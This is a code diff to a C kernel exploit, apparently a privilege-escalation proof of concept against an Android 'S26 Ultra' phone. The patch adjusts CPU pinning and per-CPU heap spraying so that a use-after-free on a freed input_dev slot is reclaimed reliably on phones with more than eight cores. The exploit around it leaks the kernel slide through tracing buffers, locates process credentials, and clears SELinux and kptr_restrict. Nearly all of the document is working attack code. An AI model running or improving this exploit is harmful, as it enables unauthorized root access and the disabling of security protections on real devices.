@@ -38,6 +38,61 @@
 #define BUF_BYTES (16UL << 20)
 #define SPRAY_LEN 1664UL
 #define SPRAY_PAIRS 24
+/* Snapdragon S26 Ultra has 8 cores. Exynos 2600 has 10, and a kmalloc
+ * freelist is per-CPU, so a hard cap of 8 never refills the CPU that
+ * freed the input_dev. */
+#define CVE_CPU_CAP 32
+
+static int g_oncpu[CVE_CPU_CAP];
+static int g_nonline;
+static int g_reclaim_cpu = -1;
+
+static void cpus_ensure(void)
+{
+    cpu_set_t allow;
+
+    if (g_nonline > 0)
+        return;
+    if (sched_getaffinity(0, sizeof(allow), &allow) != 0) {
+        for (int c = 0; c < 8; c++)
+            g_oncpu[g_nonline++] = c;
+        return;
+    }
+    for (int c = 0; c < CPU_SETSIZE && g_nonline < CVE_CPU_CAP; c++) {
+        if (CPU_ISSET(c, &allow))
+            g_oncpu[g_nonline++] = c;
+    }
+    if (g_nonline == 0) {
+        for (int c = 0; c < 8; c++)
+            g_oncpu[g_nonline++] = c;
+    }
+}
+
+/* Keep destroy, the spray and the pad report on one CPU when the phone
+ * has cores the old 0..7 loop never touched. Eight-core phones keep the
+ * spread that already lands the store. */
+static int pin_reclaim(cpu_set_t *saved)
+{
+    cpu_set_t one;
+
+    cpus_ensure();
+    if (g_nonline <= 8)
+        return -1;
+    if (sched_getaffinity(0, sizeof(*saved), saved) != 0)
+        return -1;
+    if (g_reclaim_cpu < 0)
+        g_reclaim_cpu = g_oncpu[0];
+    CPU_ZERO(&one);
+    CPU_SET(g_reclaim_cpu, &one);
+    if (sched_setaffinity(0, sizeof(one), &one) != 0)
+        return -1;
+    return 0;
+}
+
+static void unpin_reclaim(const cpu_set_t *saved)
+{
+    sched_setaffinity(0, sizeof(*saved), saved);
+}
 
 /* Derived by poc/99491/derive_s26u.py from out/s26ultra. */
 #include "s26u_runtime.h"
@@ -253,29 +308,43 @@ static void spray_drain(void)
 static int spray_fire(long n, const unsigned char *buf)
 {
     cpu_set_t saved, one;
-    long per_cpu, done = 0;
+    int ids[CVE_CPU_CAP];
+    int ncpu = 0;
+    long done = 0;
 
+    if (n <= 0)
+        return 0;
     if (sched_getaffinity(0, sizeof(saved), &saved) < 0)
         return -1;
-    per_cpu = n / 8;
-    for (int c = 0; c < 8; c++) {
-        if (!CPU_ISSET(c, &saved))
+    for (int c = 0; c < CPU_SETSIZE && ncpu < CVE_CPU_CAP; c++) {
+        if (CPU_ISSET(c, &saved))
+            ids[ncpu++] = c;
+    }
+    if (ncpu == 0)
+        return -1;
+    for (int i = 0; i < ncpu; i++) {
+        long count = n / ncpu + (i < (n % ncpu) ? 1 : 0);
+
+        if (count <= 0)
             continue;
         CPU_ZERO(&one);
-        CPU_SET(c, &one);
-        sched_setaffinity(0, sizeof(one), &one);
-        for (long i = 0; i < per_cpu; i++) {
-            int p = (int)((done + i) % SPRAY_PAIRS);
+        CPU_SET(ids[i], &one);
+        if (sched_setaffinity(0, sizeof(one), &one) != 0) {
+            sched_setaffinity(0, sizeof(saved), &saved);
+            return -1;
+        }
+        for (long k = 0; k < count; k++) {
+            int p = (int)((done + k) % SPRAY_PAIRS);
 
             if (write(spray_fd[p][0], buf, SPRAY_LEN) != (ssize_t)SPRAY_LEN) {
                 sched_setaffinity(0, sizeof(saved), &saved);
                 return -1;
             }
         }
-        done += per_cpu;
+        done += count;
     }
     sched_setaffinity(0, sizeof(saved), &saved);
-    return 0;
+    return done == n ? 0 : -1;
 }
 
 static int spray_spread(long n, long ms, const unsigned char *buf)
@@ -372,7 +441,8 @@ static void trace_clear(void)
 {
     wr(TR "/tracing_on", "0");
     wr(TR "/trace", "\n");
-    for (int c = 0; c < 8; c++) {
+    for (int c_i = 0; c_i < g_nonline; c_i++) {
+        int c = g_oncpu[c_i];
         unsigned char tmp[65536];
         while (read_cpu(c, tmp, sizeof(tmp)) > 0)
             ;
@@ -468,7 +538,8 @@ static unsigned long long leak_slide(int *ok)
     pump_until_start(fp, now_ms() + 2000);
     usleep(300000);
     wr(TR "/tracing_on", "0");
-    for (int c2 = 0; c2 < 8; c2++) {
+    for (int c2_i = 0; c2_i < g_nonline; c2_i++) {
+        int c2 = g_oncpu[c2_i];
         long n = read_cpu(c2, raw, BUF_BYTES);
 
         if (n > 0)
@@ -530,7 +601,8 @@ static unsigned long long find_cred(int pid, unsigned long long slide)
         return 0;
     g_dumpcred = getenv("DUMPCRED") != NULL;
     wr(TR "/tracing_on", "0");
-    for (int cpu = 0; cpu < 8; cpu++) {
+    for (int cpu_i = 0; cpu_i < g_nonline; cpu_i++) {
+        int cpu = g_oncpu[cpu_i];
         long n = read_cpu(cpu, raw, BUF_BYTES);
 
         if (n > 0)
@@ -695,7 +767,8 @@ static int spray_verify(unsigned char *buf, unsigned long long target,
         spray_spread(2048, 40, buf);
         wr(TR "/tracing_on", "0");
         if (rawv) {
-            for (int cpu = 0; cpu < 8; cpu++) {
+            for (int cpu_i = 0; cpu_i < g_nonline; cpu_i++) {
+                int cpu = g_oncpu[cpu_i];
                 long n = read_cpu(cpu, rawv, BUF_BYTES);
 
                 if (n <= 0)
@@ -792,7 +865,8 @@ static unsigned long long find_cred_scan(int pid, unsigned long long slide)
 
     if (!raw)
         return 0;
-    for (int cpu = 0; cpu < 8; cpu++) {
+    for (int cpu_i = 0; cpu_i < g_nonline; cpu_i++) {
+        int cpu = g_oncpu[cpu_i];
         long n = read_cpu(cpu, raw, BUF_BYTES);
 
         if (n <= 0)
@@ -874,7 +948,8 @@ static unsigned long long scan_sig(int pid)
         raw = malloc(BUF_BYTES);
     if (!raw)
         return 0;
-    for (int cpu = 0; cpu < 8; cpu++) {
+    for (int cpu_i = 0; cpu_i < g_nonline; cpu_i++) {
+        int cpu = g_oncpu[cpu_i];
         long n = read_cpu(cpu, raw, BUF_BYTES);
 
         if (n > 0)
@@ -1018,6 +1093,8 @@ static int exploit_main(int argc, char **argv)
     pid_t victim = -1;
     int gp[2] = { -1, -1 }, rp[2] = { -1, -1 };
     int done = 0;
+    cpu_set_t reclaim_saved;
+    int reclaim_pinned = 0;
 
     setvbuf(stdout, NULL, _IONBF, 0);
     setenv("ROOTW", "1", 1);
@@ -1035,6 +1112,7 @@ static int exploit_main(int argc, char **argv)
     }
     if (spray_setup() != 0)
         return 1;
+    cpus_ensure();
     buf = malloc(SPRAY_LEN);
     if (!buf)
         return 1;
@@ -1075,7 +1153,8 @@ static int exploit_main(int argc, char **argv)
         usleep(100000);
         raw3 = malloc(BUF_BYTES);
         if (raw3) {
-            for (int cpu3 = 0; cpu3 < 8; cpu3++) {
+            for (int cpu3_i = 0; cpu3_i < g_nonline; cpu3_i++) {
+                int cpu3 = g_oncpu[cpu3_i];
                 long n3 = read_cpu(cpu3, raw3, BUF_BYTES);
 
                 if (n3 <= 0)
@@ -1131,6 +1210,11 @@ static int exploit_main(int argc, char **argv)
      * store.  The fake is primed so the following pad report lands in the
      * freed input_dev slot; SELinux and kptr_restrict are cleared next. */
     printf("[ch] pre-window: destroy + control store\n");
+    printf("[ch] cpus allowed=%d\n", g_nonline);
+    if (pin_reclaim(&reclaim_saved) == 0) {
+        reclaim_pinned = 1;
+        printf("[ch] reclaim pinned to cpu %d\n", g_reclaim_cpu);
+    }
     uhid_destroy(ft);
     close(ft);
     ft = -1;
@@ -1237,6 +1321,8 @@ static int exploit_main(int argc, char **argv)
     spray_spread(2048, 40, buf);
     uhid_input_raw(fp2, rep, sizeof(rep));
     usleep(120000);
+    if (reclaim_pinned)
+        unpin_reclaim(&reclaim_saved);
 
     for (int t = 0; t < 12 && !done; t++) {
         pid_t P;
@@ -1475,7 +1561,8 @@ static int exploit_main(int argc, char **argv)
 
             wr(TR "/tracing_on", "0");
             if (dv) {
-                for (int cpu2 = 0; cpu2 < 8; cpu2++) {
+                for (int cpu2_i = 0; cpu2_i < g_nonline; cpu2_i++) {
+                    int cpu2 = g_oncpu[cpu2_i];
                     long n2 = read_cpu(cpu2, dv, BUF_BYTES);
 
                     if (n2 > 0)
@@ -1517,7 +1604,8 @@ static int exploit_main(int argc, char **argv)
                 unsigned char *raw4 = malloc(BUF_BYTES);
 
                 if (raw4) {
-                    for (int cpu4 = 0; cpu4 < 8; cpu4++) {
+                    for (int cpu4_i = 0; cpu4_i < g_nonline; cpu4_i++) {
+                        int cpu4 = g_oncpu[cpu4_i];
                         long n4 = read_cpu(cpu4, raw4, BUF_BYTES);
 
                         if (n4 <= 0)
@@ -1580,7 +1668,8 @@ static int exploit_main(int argc, char **argv)
                 unsigned char *raw2 = malloc(BUF_BYTES);
 
                 if (raw2) {
-                    for (int cpu2 = 0; cpu2 < 8; cpu2++) {
+                    for (int cpu2_i = 0; cpu2_i < g_nonline; cpu2_i++) {
+                        int cpu2 = g_oncpu[cpu2_i];
                         long n2 = read_cpu(cpu2, raw2, BUF_BYTES);
 
                         if (n2 <= 0)
@@ -1621,7 +1710,8 @@ static int exploit_main(int argc, char **argv)
             unsigned char *rd = malloc(BUF_BYTES);
 
             if (rd) {
-                for (int cpu2 = 0; cpu2 < 8; cpu2++) {
+                for (int cpu2_i = 0; cpu2_i < g_nonline; cpu2_i++) {
+                    int cpu2 = g_oncpu[cpu2_i];
                     long n2 = read_cpu(cpu2, rd, BUF_BYTES);
 
                     if (n2 <= 0)
@@ -1663,7 +1753,8 @@ static int exploit_main(int argc, char **argv)
             if (rp2) {
                 struct pp_ctx pc = { cred, 0 };
 
-                for (int cpu2 = 0; cpu2 < 8; cpu2++) {
+                for (int cpu2_i = 0; cpu2_i < g_nonline; cpu2_i++) {
+                    int cpu2 = g_oncpu[cpu2_i];
                     long n2 = read_cpu(cpu2, rp2, BUF_BYTES);
 
                     if (n2 > 0)
@@ -1680,7 +1771,8 @@ static int exploit_main(int argc, char **argv)
             if (rp2) {
                 struct pp_ctx pc = { cred, 0 };
 
-                for (int cpu2 = 0; cpu2 < 8; cpu2++) {
+                for (int cpu2_i = 0; cpu2_i < g_nonline; cpu2_i++) {
+                    int cpu2 = g_oncpu[cpu2_i];
                     long n2 = read_cpu(cpu2, rp2, BUF_BYTES);
 
                     if (n2 > 0)
